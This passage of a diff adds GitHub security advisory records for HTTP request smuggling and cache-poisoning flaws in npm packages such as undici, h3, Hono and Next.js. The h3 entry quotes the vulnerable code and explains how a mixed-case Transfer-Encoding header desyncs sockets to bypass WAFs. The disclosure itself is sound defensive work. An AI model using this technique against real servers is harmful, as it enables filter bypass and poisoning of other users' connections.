+    "repository_advisory_url": "https://api.github.com/repos/nodejs/undici/security-advisories/GHSA-2mjp-6q6p-2qxm",
+    "source_code_location": "https://github.com/nodejs/undici",
+    "identifiers": [
+      {
+        "value": "GHSA-2mjp-6q6p-2qxm",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-1525",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/nodejs/undici/security/advisories/GHSA-2mjp-6q6p-2qxm",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-1525",
+      "https://hackerone.com/reports/3556037",
+      "https://cna.openjsf.org/security-advisories.html",
+      "https://cwe.mitre.org/data/definitions/444.html",
+      "https://www.rfc-editor.org/rfc/rfc9110.html#section-8.6",
+      "https://github.com/advisories/GHSA-2mjp-6q6p-2qxm"
+    ],
+    "published_at": "2026-03-13T20:07:03Z",
+    "updated_at": "2026-03-13T20:07:05Z",
+    "github_reviewed_at": "2026-03-13T20:07:03Z",
+    "nvd_published_at": "2026-03-12T20:16:02Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": "< 6.24.0",
+        "first_patched_version": "6.24.0",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "undici"
+        },
+        "vulnerable_version_range": ">= 7.0.0, < 7.24.0",
+        "first_patched_version": "7.24.0",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:L/A:L",
+        "score": 6.5
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "mcollina",
+          "id": 52195,
+          "node_id": "MDQ6VXNlcjUyMTk1",
+          "avatar_url": "https://avatars.githubusercontent.com/u/52195?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/mcollina",
+          "html_url": "https://github.com/mcollina",
+          "followers_url": "https://api.github.com/users/mcollina/followers",
+          "following_url": "https://api.github.com/users/mcollina/following{/other_user}",
+          "gists_url": "https://api.github.com/users/mcollina/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/mcollina/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/mcollina/subscriptions",
+          "organizations_url": "https://api.github.com/users/mcollina/orgs",
+          "repos_url": "https://api.github.com/users/mcollina/repos",
+          "events_url": "https://api.github.com/users/mcollina/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/mcollina/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "remediation_developer"
+      },
+      {
+        "user": {
+          "login": "UlisesGascon",
+          "id": 5110813,
+          "node_id": "MDQ6VXNlcjUxMTA4MTM=",
+          "avatar_url": "https://avatars.githubusercontent.com/u/5110813?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/UlisesGascon",
+          "html_url": "https://github.com/UlisesGascon",
+          "followers_url": "https://api.github.com/users/UlisesGascon/followers",
+          "following_url": "https://api.github.com/users/UlisesGascon/following{/other_user}",
+          "gists_url": "https://api.github.com/users/UlisesGascon/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/UlisesGascon/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/UlisesGascon/subscriptions",
+          "organizations_url": "https://api.github.com/users/UlisesGascon/orgs",
+          "repos_url": "https://api.github.com/users/UlisesGascon/repos",
+          "events_url": "https://api.github.com/users/UlisesGascon/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/UlisesGascon/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "remediation_reviewer"
+      }
+    ],
+    "comments": 2,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:L/A:L",
+      "score": 6.5
+    },
+    "epss": {
+      "percentage": 0.0056,
+      "percentile": 0.46843
+    }
+  },
+  {
+    "ghsa_id": "GHSA-mp2g-9vg9-f4cg",
+    "cve_id": "CVE-2026-23527",
+    "url": "https://api.github.com/advisories/GHSA-mp2g-9vg9-f4cg",
+    "html_url": "https://github.com/advisories/GHSA-mp2g-9vg9-f4cg",
+    "summary": "h3 v1 has Request Smuggling (TE.TE) issue",
+    "description": "I was digging into h3 v1 (specifically v1.15.4) and found a critical HTTP Request Smuggling vulnerability.\n\nBasically, `readRawBody` is doing a strict case-sensitive check for the Transfer-Encoding header. It explicitly looks for \"chunked\", but per the RFC, this header should be case-insensitive.\n\n**The Bug**: If I send a request with Transfer-Encoding: ChuNked (mixed case), h3 misses it. Since it doesn't see \"chunked\" and there's no Content-Length, it assumes the body is empty and processes the request immediately.\n\nThis leaves the actual body sitting on the socket, which triggers a classic TE.TE Desync (Request Smuggling) if the app is running behind a Layer 4 proxy or anything that doesn't normalize headers (like AWS NLB or Node proxies).\n\n**Vulnerable Code** (`src/utils/body.ts`):\n\n```js\nif (\n    !Number.parseInt(event.node.req.headers[\"content-length\"] || \"\") &&\n    !String(event.node.req.headers[\"transfer-encoding\"] ?? \"\")\n      .split(\",\")\n      .map((e) => e.trim())\n      .filter(Boolean)\n      .includes(\"chunked\") // <--- This is the issue. \"ChuNkEd\" returns false here.\n  ) {\n    return Promise.resolve(undefined);\n  }\n```\n\nI verified this locally:\n\n- Sent a `Transfer-Encoding: ChunKed` request without a closing 0 chunk.\n- Express hangs (correctly waiting for data).\n- h3 responds immediately (vulnerable, thinks body is length 0).\n\n**Impact**: Since H3/Nuxt/Nitro is often used in containerized setups behind TCP load balancers, an attacker can use this to smuggle requests past WAFs or desynchronize the socket to poison other users' connections.\n\n**Fix**: Just need to normalize the header value before checking: ` .map((e) => e.trim().toLowerCase())`",
+    "type": "reviewed",
+    "severity": "high",
+    "repository_advisory_url": "https://api.github.com/repos/h3js/h3/security-advisories/GHSA-mp2g-9vg9-f4cg",
+    "source_code_location": "https://github.com/h3js/h3",
+    "identifiers": [
+      {
+        "value": "GHSA-mp2g-9vg9-f4cg",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2026-23527",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/h3js/h3/security/advisories/GHSA-mp2g-9vg9-f4cg",
+      "https://github.com/h3js/h3/releases/tag/v1.15.5",
+      "https://nvd.nist.gov/vuln/detail/CVE-2026-23527",
+      "https://github.com/h3js/h3/commit/618ccf4f37b8b6148bea7f36040471af45bfb097",
+      "https://simonkoeck.com/writeups/h3-transfer-encoding-request-smuggling",
+      "https://github.com/advisories/GHSA-mp2g-9vg9-f4cg"
+    ],
+    "published_at": "2026-01-15T20:10:51Z",
+    "updated_at": "2026-04-13T16:47:53Z",
+    "github_reviewed_at": "2026-01-15T20:10:51Z",
+    "nvd_published_at": "2026-01-15T20:16:05Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "h3"
+        },
+        "vulnerable_version_range": "<= 1.15.4",
+        "first_patched_version": "1.15.5",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:H/A:L",
+        "score": 8.9
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "simonkoeck",
+          "id": 54739715,
+          "node_id": "MDQ6VXNlcjU0NzM5NzE1",
+          "avatar_url": "https://avatars.githubusercontent.com/u/54739715?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/simonkoeck",
+          "html_url": "https://github.com/simonkoeck",
+          "followers_url": "https://api.github.com/users/simonkoeck/followers",
+          "following_url": "https://api.github.com/users/simonkoeck/following{/other_user}",
+          "gists_url": "https://api.github.com/users/simonkoeck/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/simonkoeck/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/simonkoeck/subscriptions",
+          "organizations_url": "https://api.github.com/users/simonkoeck/orgs",
+          "repos_url": "https://api.github.com/users/simonkoeck/repos",
+          "events_url": "https://api.github.com/users/simonkoeck/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/simonkoeck/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "reporter"
+      }
+    ],
+    "comments": 2,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:H/I:H/A:L",
+      "score": 8.9
+    },
+    "epss": {
+      "percentage": 0.00626,
+      "percentile": 0.50524
+    }
+  },
+  {
+    "ghsa_id": "GHSA-q7jf-gf43-6x6p",
+    "cve_id": "CVE-2025-71381",
+    "url": "https://api.github.com/advisories/GHSA-q7jf-gf43-6x6p",
+    "html_url": "https://github.com/advisories/GHSA-q7jf-gf43-6x6p",
+    "summary": "Hono vulnerable to Vary Header Injection leading to potential CORS Bypass",
+    "description": "### Summary  \nA flaw in the CORS middleware allowed request `Vary` headers to be reflected into the response, enabling attacker-controlled `Vary` values and potentially affecting cache behavior.\n\n### Details  \nThe middleware previously copied the `Vary` header from the request when `origin` was not set to `\"*\"`.  Since `Vary` is a response header that should only be managed by the server, this could allow an attacker to influence caching behavior or cause inconsistent CORS handling.\n\nMost environments will see impact only when shared caches or proxies rely on the `Vary` header. The practical effect varies by configuration.\n\n### Impact  \nMay cause cache key pollution and inconsistent CORS enforcement in certain setups. No direct confidentiality, integrity, or availability impact in default configurations.  \n\n### Resolution  \nUpdate to the latest patched release. The CORS middleware has been corrected to handle `Vary` exclusively as a response header.",
+    "type": "reviewed",
+    "severity": "medium",
+    "repository_advisory_url": "https://api.github.com/repos/honojs/hono/security-advisories/GHSA-q7jf-gf43-6x6p",
+    "source_code_location": "https://github.com/honojs/hono",
+    "identifiers": [
+      {
+        "value": "GHSA-q7jf-gf43-6x6p",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2025-71381",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/honojs/hono/security/advisories/GHSA-q7jf-gf43-6x6p",
+      "https://github.com/honojs/hono/commit/d9b8b4b73b4f997994f2764013207365fe711282",
+      "https://nvd.nist.gov/vuln/detail/CVE-2025-71381",
+      "https://www.vulncheck.com/advisories/hono-vary-header-injection-in-cors-middleware",
+      "https://github.com/advisories/GHSA-q7jf-gf43-6x6p"
+    ],
+    "published_at": "2025-10-24T19:15:13Z",
+    "updated_at": "2026-10-02T18:28:56Z",
+    "github_reviewed_at": "2025-10-24T19:15:13Z",
+    "nvd_published_at": null,
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "hono"
+        },
+        "vulnerable_version_range": "< 4.10.3",
+        "first_patched_version": "4.10.3",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:L/A:N",
+        "score": 4.2
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "gigatechcode",
+          "id": 206863209,
+          "node_id": "U_kgDODFR7aQ",
+          "avatar_url": "https://avatars.githubusercontent.com/u/206863209?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/gigatechcode",
+          "html_url": "https://github.com/gigatechcode",
+          "followers_url": "https://api.github.com/users/gigatechcode/followers",
+          "following_url": "https://api.github.com/users/gigatechcode/following{/other_user}",
+          "gists_url": "https://api.github.com/users/gigatechcode/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/gigatechcode/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/gigatechcode/subscriptions",
+          "organizations_url": "https://api.github.com/users/gigatechcode/orgs",
+          "repos_url": "https://api.github.com/users/gigatechcode/repos",
+          "events_url": "https://api.github.com/users/gigatechcode/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/gigatechcode/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "analyst"
+      }
+    ],
+    "comments": 16,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:L/I:L/A:N",
+      "score": 4.2
+    },
+    "epss": {
+      "percentage": 0.00292,
+      "percentile": 0.21565
+    }
+  },
+  {
+    "ghsa_id": "GHSA-67rr-84xm-4c7r",
+    "cve_id": "CVE-2025-49826",
+    "url": "https://api.github.com/advisories/GHSA-67rr-84xm-4c7r",
+    "html_url": "https://github.com/advisories/GHSA-67rr-84xm-4c7r",
+    "summary": "Next.JS vulnerability can lead to DoS via cache poisoning ",
+    "description": "### Summary\nA vulnerability affecting Next.js has been addressed. It impacted versions 15.0.4 through 15.1.8 and involved a cache poisoning bug leading to a Denial of Service (DoS) condition.\n\nUnder certain conditions, this issue may allow a HTTP 204 response to be cached for static pages, leading to the 204 response being served to all users attempting to access the page\n\nMore details: [CVE-2025-49826](https://vercel.com/changelog/cve-2025-49826)\n\n## Credits\n- Allam Rachid [zhero;](https://zhero-web-sec.github.io/research-and-things/)\n- Allam Yasser (inzo)",
+    "type": "reviewed",
+    "severity": "high",
+    "repository_advisory_url": "https://api.github.com/repos/vercel/next.js/security-advisories/GHSA-67rr-84xm-4c7r",
+    "source_code_location": "https://github.com/vercel/next.js",
+    "identifiers": [
+      {
+        "value": "GHSA-67rr-84xm-4c7r",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2025-49826",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/vercel/next.js/security/advisories/GHSA-67rr-84xm-4c7r",
+      "https://github.com/vercel/next.js/commit/16bfce64ef2157f2c1dfedcfdb7771bc63103fd2",
+      "https://github.com/vercel/next.js/commit/a15b974ed707d63ad4da5b74c1441f5b7b120e93",
+      "https://vercel.com/changelog/cve-2025-49826",
+      "https://nvd.nist.gov/vuln/detail/CVE-2025-49826",
+      "https://github.com/vercel/next.js/releases/tag/v15.1.8",
+      "https://github.com/advisories/GHSA-67rr-84xm-4c7r"
+    ],
+    "published_at": "2025-07-03T21:14:48Z",
+    "updated_at": "2025-07-03T21:49:54Z",
+    "github_reviewed_at": "2025-07-03T21:14:48Z",
+    "nvd_published_at": "2025-07-03T21:15:27Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "next"
+        },
+        "vulnerable_version_range": ">= 15.0.4-canary.51, < 15.1.8",
+        "first_patched_version": "15.1.8",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 7.5
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "cold-try",
+          "id": 54223593,
+          "node_id": "MDQ6VXNlcjU0MjIzNTkz",
+          "avatar_url": "https://avatars.githubusercontent.com/u/54223593?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/cold-try",
+          "html_url": "https://github.com/cold-try",
+          "followers_url": "https://api.github.com/users/cold-try/followers",
+          "following_url": "https://api.github.com/users/cold-try/following{/other_user}",
+          "gists_url": "https://api.github.com/users/cold-try/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/cold-try/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/cold-try/subscriptions",
+          "organizations_url": "https://api.github.com/users/cold-try/orgs",
+          "repos_url": "https://api.github.com/users/cold-try/repos",
+          "events_url": "https://api.github.com/users/cold-try/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/cold-try/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "finder"
+      }
+    ],
+    "comments": 10,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+      "score": 7.5
+    },
+    "epss": {
+      "percentage": 0.01133,
+      "percentile": 0.66504
+    }
+  },
+  {
+    "ghsa_id": "GHSA-r2fc-ccr8-96c4",
+    "cve_id": "CVE-2025-49005",
+    "url": "https://api.github.com/advisories/GHSA-r2fc-ccr8-96c4",
+    "html_url": "https://github.com/advisories/GHSA-r2fc-ccr8-96c4",
+    "summary": "Next.js has a Cache poisoning vulnerability due to omission of the Vary header",
+    "description": "### Summary\n\nA cache poisoning issue in **Next.js App Router >=15.3.0 and < 15.3.3** may have allowed RSC payloads to be cached and served in place of HTML, under specific conditions involving middleware and redirects. This issue has been fixed in **Next.js 15.3.3**.\n\nUsers on affected versions should **upgrade immediately** and **redeploy** to ensure proper caching behavior.\n\nMore details: [CVE-2025-49005](https://vercel.com/changelog/cve-2025-49005)",
+    "type": "reviewed",
+    "severity": "low",
+    "repository_advisory_url": "https://api.github.com/repos/vercel/next.js/security-advisories/GHSA-r2fc-ccr8-96c4",
+    "source_code_location": "https://github.com/vercel/next.js",
+    "identifiers": [
+      {
+        "value": "GHSA-r2fc-ccr8-96c4",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2025-49005",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/vercel/next.js/security/advisories/GHSA-r2fc-ccr8-96c4",
+      "https://github.com/vercel/next.js/pull/79939",
+      "https://github.com/vercel/next.js/releases/tag/v15.3.3",
+      "https://vercel.com/changelog/cve-2025-49005",
+      "https://nvd.nist.gov/vuln/detail/CVE-2025-49005",
+      "https://github.com/vercel/next.js/issues/79346",
+      "https://github.com/vercel/next.js/commit/ec202eccf05820b60c6126d6411fe16766ecc066",
+      "https://github.com/advisories/GHSA-r2fc-ccr8-96c4"
+    ],
+    "published_at": "2025-07-03T20:30:18Z",
+    "updated_at": "2025-07-03T21:49:02Z",
+    "github_reviewed_at": "2025-07-03T20:30:18Z",
+    "nvd_published_at": "2025-07-03T21:15:26Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "next"
+        },
+        "vulnerable_version_range": ">= 15.3.0, < 15.3.3",
+        "first_patched_version": "15.3.3",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:L/A:N",
+        "score": 3.7
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:L/A:N",
+      "score": 3.7
+    },
+    "epss": {
+      "percentage": 0.00491,
+      "percentile": 0.42519
+    }
+  },
+  {
+    "ghsa_id": "GHSA-4q56-crqp-v477",
+    "cve_id": "CVE-2025-31137",
+    "url": "https://api.github.com/advisories/GHSA-4q56-crqp-v477",
+    "html_url": "https://github.com/advisories/GHSA-4q56-crqp-v477",
+    "summary": "Remix and React Router allow URL manipulation via Host / X-Forwarded-Host headers",
+    "description": "### Impact\n\nWe received a report about a vulnerability in Remix/React Router that affects all Remix 2 and React Router 7 consumers using the Express adapter. Basically, this vulnerability allows anyone to spoof the URL used in an incoming `Request` by putting a URL pathname in the port section of a URL that is part of a `Host` or `X-Forwarded-Host` header sent to a Remix/React Router request handler.\n\n### Patches\n\nThis issue has been patched and released in Remix 2.16.3 React Router 7.4.1.\n\n### Credits\n\n- Rachid Allam (zhero;)\n- Yasser Allam (inzo_)",
+    "type": "reviewed",
+    "severity": "high",
+    "repository_advisory_url": "https://api.github.com/repos/remix-run/react-router/security-advisories/GHSA-4q56-crqp-v477",
+    "source_code_location": "https://github.com/remix-run/react-router",
+    "identifiers": [
+      {
+        "value": "GHSA-4q56-crqp-v477",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2025-31137",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/remix-run/react-router/security/advisories/GHSA-4q56-crqp-v477",
+      "https://nvd.nist.gov/vuln/detail/CVE-2025-31137",
+      "https://github.com/advisories/GHSA-4q56-crqp-v477"
+    ],
+    "published_at": "2025-04-01T22:23:33Z",
+    "updated_at": "2025-04-01T22:23:35Z",
+    "github_reviewed_at": "2025-04-01T22:23:33Z",
+    "nvd_published_at": "2025-04-01T19:15:45Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "@react-router/express"
+        },
+        "vulnerable_version_range": ">= 7.0.0, < 7.4.1",
+        "first_patched_version": "7.4.1",
+        "vulnerable_functions": [
+
+        ]
+      },
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "@remix-run/express"
+        },
+        "vulnerable_version_range": ">= 2.11.1, < 2.16.3",
+        "first_patched_version": "2.16.3",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+        "score": 7.5
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "cold-try",
+          "id": 54223593,
+          "node_id": "MDQ6VXNlcjU0MjIzNTkz",
+          "avatar_url": "https://avatars.githubusercontent.com/u/54223593?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/cold-try",
+          "html_url": "https://github.com/cold-try",
+          "followers_url": "https://api.github.com/users/cold-try/followers",
+          "following_url": "https://api.github.com/users/cold-try/following{/other_user}",
+          "gists_url": "https://api.github.com/users/cold-try/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/cold-try/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/cold-try/subscriptions",
+          "organizations_url": "https://api.github.com/users/cold-try/orgs",
+          "repos_url": "https://api.github.com/users/cold-try/repos",
+          "events_url": "https://api.github.com/users/cold-try/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/cold-try/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "finder"
+      }
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+      "score": 7.5
+    },
+    "epss": {
+      "percentage": 0.01201,
+      "percentile": 0.68627
+    }
+  },
+  {
+    "ghsa_id": "GHSA-77r5-gw3j-2mpf",
+    "cve_id": "CVE-2024-34350",
+    "url": "https://api.github.com/advisories/GHSA-77r5-gw3j-2mpf",
+    "html_url": "https://github.com/advisories/GHSA-77r5-gw3j-2mpf",
+    "summary": "Next.js Vulnerable to HTTP Request Smuggling",
+    "description": "### Impact\nInconsistent interpretation of a crafted HTTP request meant that requests are treated as both a single request, and two separate requests by Next.js, leading to desynchronized responses. This led to a response queue poisoning vulnerability in the affected Next.js versions.\n\nFor a request to be exploitable, the affected route also had to be making use of the [rewrites](https://nextjs.org/docs/app/api-reference/next-config-js/rewrites) feature in Next.js.\n\n### Patches\nThe vulnerability is resolved in Next.js `13.5.1` and newer. This includes Next.js `14.x`.\n\n### Workarounds\nThere are no official workarounds for this vulnerability. We recommend that you upgrade to a safe version.\n\n### References\nhttps://portswigger.net/web-security/request-smuggling/advanced/response-queue-poisoning",
+    "type": "reviewed",
+    "severity": "high",
+    "repository_advisory_url": "https://api.github.com/repos/vercel/next.js/security-advisories/GHSA-77r5-gw3j-2mpf",
+    "source_code_location": "https://github.com/vercel/next.js",
+    "identifiers": [
+      {
+        "value": "GHSA-77r5-gw3j-2mpf",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2024-34350",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/vercel/next.js/security/advisories/GHSA-77r5-gw3j-2mpf",
+      "https://github.com/vercel/next.js/commit/44eba020c615f0d9efe431f84ada67b81576f3f5",
+      "https://github.com/vercel/next.js/compare/v13.5.0...v13.5.1",
+      "https://nvd.nist.gov/vuln/detail/CVE-2024-34350",
+      "https://github.com/advisories/GHSA-77r5-gw3j-2mpf"
+    ],
+    "published_at": "2024-05-09T21:07:00Z",
+    "updated_at": "2024-07-09T18:28:21Z",
+    "github_reviewed_at": "2024-05-09T21:07:00Z",
+    "nvd_published_at": "2024-05-14T15:38:41Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "next"
+        },
+        "vulnerable_version_range": ">= 13.4.0, < 13.5.1",
+        "first_patched_version": "13.5.1",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
+        "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:L/I:H/A:N",
+        "score": 7.5
+      },
+      "cvss_v4": {
+        "vector_string": null,
+        "score": 0.0
+      }
+    },
+    "cwes": [
+      {
+        "cwe_id": "CWE-444",
+        "name": "Inconsistent Interpretation of HTTP Requests"
+      }
+    ],
+    "credits": [
+      {
+        "user": {
+          "login": "elifoster-block",
+          "id": 81640369,
+          "node_id": "MDQ6VXNlcjgxNjQwMzY5",
+          "avatar_url": "https://avatars.githubusercontent.com/u/81640369?v=4",
+          "gravatar_id": "",
+          "url": "https://api.github.com/users/elifoster-block",
+          "html_url": "https://github.com/elifoster-block",
+          "followers_url": "https://api.github.com/users/elifoster-block/followers",
+          "following_url": "https://api.github.com/users/elifoster-block/following{/other_user}",
+          "gists_url": "https://api.github.com/users/elifoster-block/gists{/gist_id}",
+          "starred_url": "https://api.github.com/users/elifoster-block/starred{/owner}{/repo}",
+          "subscriptions_url": "https://api.github.com/users/elifoster-block/subscriptions",
+          "organizations_url": "https://api.github.com/users/elifoster-block/orgs",
+          "repos_url": "https://api.github.com/users/elifoster-block/repos",
+          "events_url": "https://api.github.com/users/elifoster-block/events{/privacy}",
+          "received_events_url": "https://api.github.com/users/elifoster-block/received_events",
+          "type": "User",
+          "user_view_type": "public",
+          "site_admin": false
+        },
+        "type": "finder"
+      }
+    ],
+    "comments": 1,
+    "cvss": {
+      "vector_string": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:C/C:L/I:H/A:N",
+      "score": 7.5
+    },
+    "epss": {
+      "percentage": 0.0119,
+      "percentile": 0.67513
+    }
+  },
+  {
+    "ghsa_id": "GHSA-86fc-f9gr-v533",
+    "cve_id": "CVE-2024-27922",
+    "url": "https://api.github.com/advisories/GHSA-86fc-f9gr-v533",
+    "html_url": "https://github.com/advisories/GHSA-86fc-f9gr-v533",
+    "summary": "HTTP Handling Vulnerability in the Bare server",
+    "description": "### Impact\nThis vulnerability relates to insecure handling of HTTP requests by the @tomphttp/bare-server-node package. This flaw potentially exposes the users of the package to manipulation of their web traffic. The impact may vary depending on the specific usage of the package but it can potentially affect any system where this package is in use.\n\n### Patches\nYes, the problem has been patched. We advise all users to upgrade to version @tomphttp/bare-server-node@2.0.2 as soon as possible.\n\n### Workarounds\nGiven the nature of the vulnerability, the most effective solution is to upgrade to the patched version of the package. Specific workaround strategies will be disclosed later due to security considerations.\n\n### References\nFurther information about this vulnerability will be provided at a later date to provide users with an opportunity to upgrade to a patched version and to prevent potential exploitation of the vulnerability. Users are advised to follow the repository announcements and updates.",
+    "type": "reviewed",
+    "severity": "critical",
+    "repository_advisory_url": "https://api.github.com/repos/tomphttp/bare-server-node/security-advisories/GHSA-86fc-f9gr-v533",
+    "source_code_location": "https://github.com/tomphttp/bare-server-node",
+    "identifiers": [
+      {
+        "value": "GHSA-86fc-f9gr-v533",
+        "type": "GHSA"
+      },
+      {
+        "value": "CVE-2024-27922",
+        "type": "CVE"
+      }
+    ],
+    "references": [
+      "https://github.com/tomphttp/bare-server-node/security/advisories/GHSA-86fc-f9gr-v533",
+      "https://nvd.nist.gov/vuln/detail/CVE-2024-27922",
+      "https://github.com/advisories/GHSA-86fc-f9gr-v533"
+    ],
+    "published_at": "2024-03-05T16:24:31Z",
+    "updated_at": "2024-03-21T18:25:30Z",
+    "github_reviewed_at": "2024-03-05T16:24:31Z",
+    "nvd_published_at": "2024-03-21T02:52:21Z",
+    "withdrawn_at": null,
+    "vulnerabilities": [
+      {
+        "package": {
+          "ecosystem": "npm",
+          "name": "@tomphttp/bare-server-node"
+        },
+        "vulnerable_version_range": "< 2.0.2",
+        "first_patched_version": "2.0.2",
+        "vulnerable_functions": [
+
+        ]
+      }
+    ],
+    "cvss_severities": {
+      "cvss_v3": {
